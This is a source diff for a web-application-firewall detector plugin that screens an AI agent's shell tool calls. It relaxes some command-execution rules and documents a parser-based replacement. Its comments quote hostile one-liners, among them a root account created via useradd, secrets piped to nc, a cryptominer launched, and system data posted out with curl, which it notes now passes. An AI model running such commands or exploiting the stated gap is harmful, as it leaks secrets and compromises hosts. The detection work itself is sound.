@@ -38,15 +38,31 @@ var ruleFamilies = []struct {
 	{"944", "CG-CODE-001", "Java code injection"},
 }
 
-// toolCallSkipped are CRS rules not applied to a tool call. 932250
-// and 932260 are "direct Unix command execution": they match a value that is
+// toolCallSkipped are CRS rules not applied to a tool call. 932230, 932235,
+// 932250 and 932260 are the Unix command rules: they match a value that is
 // itself a command, which is what the argument of every shell tool call is,
-// so `wget -qO- URL | tar xz` and `curl -s URL | jq .` were blocked on every
-// call. A prompt, a reply or a tool result is not a command to run, so the
-// rules stay there. The exclusion loses attacks only these rules caught
-// (`useradd -o -u 0`, `printenv SECRET | nc`, `nohup ./xmrig`); the Bench
-// residual suite records them. Every other rule id applies to every direction.
-var toolCallSkipped = map[string]bool{"932250": true, "932260": true}
+// so `wget -qO- URL | tar xz`, `curl -s URL | jq .status`, `ps aux | grep node`
+// and `git log --oneline | head -5` were blocked on every call. A prompt, a
+// reply or a tool result is not a command to run, so the rules stay there.
+//
+// What these rules caught in a tool call is not all caught now. They matched
+// any command that starts with or pipes into one of a few hundred program
+// names, whatever it did. In their place cigua-code-safety reads the command
+// with a shell parser for six things it does: credential files read or sent,
+// the environment sent, a decode or a download that is run, account, sudoers
+// and authorized_keys changes, security tools switched off, the firewall
+// opened (core/app/codesafety_toolcall.go). A command outside those six is
+// allowed where CRS blocked it, for example `netstat -an | curl -d @- URL`
+// (docs/known-gaps.md lists what is known). Inside them the fallback is a
+// finding, not an allow: a command word the reader cannot resolve beside a
+// sensitive name, a command the call computes and hides, and a call too long
+// or too deep to read are each reported. Reading a shell command without
+// running it cannot be complete, so the control that does not depend on it
+// is flow control and approval of the call (docs/agent-security.md).
+//
+// Every other rule id applies to every direction, and
+// TestToolCallSkipSetIsExact holds the set to these four.
+var toolCallSkipped = map[string]bool{"932230": true, "932235": true, "932250": true, "932260": true}
 
 // ArgumentsLimit is the most arguments (JSON leaves) one call inspects. New
 // sets it as SecArgumentsLimit, so the engine and the check in Detect use
@@ -132,7 +148,7 @@ SecResponseBodyAccess Off
 // Describe lists the catalog ids this plugin implements.
 func (s *Server) Describe(context.Context, *pluginv1.DescribeRequest) (*pluginv1.PluginDescriptor, error) {
 	return &pluginv1.PluginDescriptor{
-		Name: "coraza-crs", Version: "0.5.0", Kind: pluginv1.PluginKind_PLUGIN_KIND_DETECTOR,
+		Name: "coraza-crs", Version: "0.6.0", Kind: pluginv1.PluginKind_PLUGIN_KIND_DETECTOR,
 		DetectionIds: []string{"CG-SQL-001", "CG-CODE-001"},
 		Upstream:     "corazawaf/coraza v3 + coreruleset/coreruleset v4 (OWASP)",
 	}, nil
